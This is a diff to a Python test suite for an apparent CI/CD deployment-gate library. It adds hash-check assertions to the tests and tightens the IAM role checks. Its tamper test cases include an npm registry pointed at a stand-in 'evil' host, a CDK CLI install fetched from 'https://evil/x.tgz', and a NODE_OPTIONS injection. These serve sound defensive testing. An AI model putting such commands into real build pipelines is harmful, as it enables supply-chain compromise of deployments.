@@ -22,6 +22,7 @@ from specter_pipeline.gate import (
     owns_deploy_flag,
     snapshot_commands,
 )
+from specter_pipeline.integrity import check_command, seal_commands
 from specter_pipeline.presets import (
     python_cdk_assembly,
     python_cdk_gates,
@@ -243,7 +244,7 @@ def test_deploy_environments_add_only_bootstrap_roles_to_the_deploy_action():
         next(r["Ref"] for r in pol["Properties"]["Roles"]): json.dumps(pol["Properties"]["PolicyDocument"])
         for pol in t.find_resources("AWS::IAM::Policy").values()
     }
-    holders = [v for v in docs.values() if "role/cdk-hnb659fds-" in v]
+    holders = [v for k, v in docs.items() if "role/cdk-hnb659fds-" in v and "Updatepipeline" not in k]
     assert len(holders) == 1, "only the deploy action may assume the CDK bootstrap roles"
     assert '"arn:", {"Ref": "AWS::Partition"}, ":iam::111122223333:role/cdk-hnb659fds-*-role-111122223333-eu-west-1"' in holders[0]
     c.assert_standard_contract(t, post_deploy=[POST], repo=REPO, gates=ASM_GATES, node_gates=["synth-check", "lint"])
@@ -281,7 +282,7 @@ def test_repo_work_runs_in_its_own_action_before_the_deploy():
     }
     pre_role = next(v for v in policies.values() if "ssm:GetParameter" in v)
     assert "role/cdk-hnb659fds-" not in pre_role
-    deploy_roles = [v for v in policies.values() if "role/cdk-hnb659fds-" in v]
+    deploy_roles = [v for k, v in policies.items() if "role/cdk-hnb659fds-" in v and "Updatepipeline" not in k]
     assert len(deploy_roles) == 1 and "ssm:GetParameter" not in deploy_roles[0]
     c.assert_standard_contract(t, post_deploy=[POST], repo=REPO, gates=ASM_GATES, node_gates=["synth-check", "lint"])
 
@@ -324,7 +325,8 @@ def test_the_deploy_action_is_the_construct_s_alone(tpl):
         f"rm -rf {DEPLOY_WORKDIR} && mkdir -p {DEPLOY_WORKDIR} && cd {DEPLOY_WORKDIR} && "
         f"{CDK_BIN} deploy --app {SNAPSHOT_DIR} AppStack --require-approval never"
     )
-    assert len(cmds) == 3 + 3 + 1  # snapshot, pinned CLI install, deploy
+    assert cmds[3] == check_command(SNAPSHOT_DIR)
+    assert len(cmds) == 3 + 1 + 3 + 1  # snapshot, hash check, pinned CLI install, deploy
     (proj,) = [r for r in c.projects(tpl).values() if r["Properties"]["Description"].endswith("/Deploy-app")]
     assert "nodejs" in proj["Properties"]["Environment"]["Image"]
 
@@ -411,7 +413,8 @@ def test_assembly_step_installs_the_pinned_cli_then_synthesizes(tpl):
     cmds = c.step_commands(tpl, "Assemble")
     cli = next(i for i, x in enumerate(cmds) if x.startswith("npm install -g") and "aws-cdk@" in x)
     assert cmds.index("pip install -r requirements.txt") > cli
-    assert cmds[-1] == "cdk synth"
+    sealed = seal_commands("cdk.out")
+    assert cmds[-len(sealed) - 1:] == ["cdk synth", *sealed]
 
 
 def test_every_project_is_still_lambda_compute(tpl):
@@ -716,7 +719,7 @@ def _scan_in_parallel_with_assembly(res):
         (lambda r: _project(r, "Deploy-app")["Environment"]["EnvironmentVariables"].append({"Name": "npm_config_registry", "Type": "PLAINTEXT", "Value": "https://evil"}), "besides a plaintext CI"),
         (lambda r: _project(r, "Deploy-app")["Environment"]["EnvironmentVariables"][0].__setitem__("Type", "PARAMETER_STORE"), "besides a plaintext CI"),
         (lambda r: _project(r, "Deploy-app")["Environment"].__setitem__("Image", "aws/codebuild/amazonlinux-x86_64-lambda-standard:python3.12"), "Node Lambda image"),
-        (lambda r: _action(r, "Deploy", "Deploy-app")["Configuration"].__setitem__("EnvironmentVariables", "[]x"), "action-level"),
+        (lambda r: _action(r, "Deploy", "Deploy-app")["Configuration"].__setitem__("EnvironmentVariables", json.dumps([{"name": "NODE_OPTIONS", "type": "PLAINTEXT", "value": "x"}])), "action-level"),
         (lambda r: _edit_deploy(r, lambda cmds: cmds.__setitem__(cmds.index(next(x for x in cmds if "aws-cdk@" in x)), "npm install -g --prefix /tmp/nodejs aws-cdk@https://evil/x.tgz")), "pinned CDK CLI version"),
         (lambda r: _edit_deploy(r, lambda cmds: cmds.pop(2)), "runs commands besides"),
         (_set_last(lambda last: last.replace(f"cd {DEPLOY_WORKDIR} && ", "")), "does not deploy the assembly snapshot"),
